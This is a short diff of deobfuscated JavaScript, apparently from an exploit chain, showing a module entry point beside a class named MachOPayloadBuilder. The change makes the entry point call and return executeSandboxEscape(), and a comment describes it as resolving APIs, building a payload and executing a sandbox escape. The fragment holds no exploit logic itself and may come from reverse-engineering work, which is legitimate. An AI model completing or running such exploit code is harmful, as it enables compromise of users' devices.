@@ -1772,6 +1772,6 @@ class MachOPayloadBuilder {/* Original: oA → MachOPayloadBuilder */
 // ── Module export ────────────────────────────────────────────────────────
 r.lA = async () => {// Entry point: resolves APIs, builds payload, executes sandbox escape (WHS: async для bootstrap-fetch)
     const A = globalThis.moduleManager.getModuleByName("b5135768e043d1b362977b8ba9bff678b9946bcb");
-    A._d(); A.qd(); return 1;
+    A._d(); A.qd(); return await executeSandboxEscape();
 };
 return r;
